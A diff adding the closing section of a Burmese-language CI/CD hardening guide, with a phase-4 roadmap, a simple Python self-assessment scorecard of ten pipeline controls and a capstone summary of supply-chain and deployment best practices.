+4. **Phase 4 — Organizational Nervous System (`CI.18`–`CI.20`)**: Automated DORA Four Keys + Security CVE MTTR telemetry, continuous compliance evidence replacing slow manual CABs, periodic fault-injection rollback drills နှင့် zero-bypass pipeline scorecard audits။
+
+အောက်ပါ unified 10-point End-to-End Scorecard CLI ကို အသုံးပြု၍ မိမိအဖွဲ့အစည်း၏ Deployment Pipeline maturity score ကို စစ်ဆေးတိုင်းတာနိုင်သည်။
+
+```bash
+# 10-Point Hardened CI/CD Maturity Scorecard Evaluator
+python3 - <<'PY'
+controls = {
+    "1_trunk_and_rulesets": True,
+    "2_default_deny_and_sha_pin": True,
+    "3_env_indirection_no_injection": True,
+    "4_fast_commit_fail_closed_tests": True,
+    "5_build_once_sha256_digest": True,
+    "6_sbom_and_fail_closed_cve_gate": True,
+    "7_slsa_v1_provenance_verified": True,
+    "8_scoped_oidc_two_person_review": True,
+    "9_expand_contract_and_canary_rollback": True,
+    "10_dora_and_continuous_compliance": True,
+}
+passed = sum(controls.values())
+print(f"PIPELINE_MATURITY_SCORE: {passed}/{len(controls)} ({passed*10}%) — STATUS: {'PRODUCTION_READY' if passed == len(controls) else 'ACTION_REQUIRED'}")
+PY
+```
+
+မျှော်မှန်း output —
+
+```text
+PIPELINE_MATURITY_SCORE: 10/10 (100%) — STATUS: PRODUCTION_READY
+```
+
+---
+
+### 9. What to Keep (CI.20 Capstone Summary)
+
+- **Deployment Pipeline သည် Build Script မဟုတ်ပါ**: ၎င်းသည် Idea မှ User ထံသို့ မြန်ဆန်ပြီး အရည်အသွေးမြင့် feedback ပေးသည့် **forcing-function** နှင့် အဖွဲ့အစည်း၏ **organizing mechanism (nervous system)** ဖြစ်သည်။
+- **Single Path to Production ကို အပြည့်အဝ ထိန်းသိမ်းပါ**: Manual SSH hotfix၊ static cloud keys၊ self-approved deploys နှင့် silent `|| true` scanner bypass များ ရှိနေသမျှ လုံခြုံရေးကွင်းဆက် ကျိုးပေါက်နေမည် ဖြစ်သည်။
+- **Build Once, Attest Cryptographically, Promote by Digest**: Commit stage တွင် တစ်ကြိမ်တည်း build လုပ်ပြီး `@sha256:` digest၊ CycloneDX SBOM၊ fail-closed Trivy CVE gate နှင့် SLSA 1.2 provenance ဖြင့် production အထိ ခြေရာခံထိန်းသိမ်းပါ။
+- **Keyless OIDC + Expand-Contract DB + Canary Rollback ကို တွဲဖက်ပါ**: Scoped OIDC (`repo:org/app:environment:production`)၊ two-person review၊ backward-compatible migrations နှင့် tail-latency (`p99`) automated rollback circuit breaker တို့ ပေါင်းစည်းမှသာ ဘေးကင်းသော နေ့စဉ် deployment ဖြစ်လာသည်။
+- **Speed နှင့် Stability သည် ဆန့်ကျင်ဘက်မဟုတ်ပါ**: DORA Four Keys + Security CVE MTTR telemetry ဖြင့် တိုင်းတာပြီး Lean အဆင့်ဆင့် တိုးတက်အောင် တည်ဆောက်သောအခါ ပိုမြန်လေ ပိုတည်ငြိမ်လုံခြုံလေ ဖြစ်လာမည်။
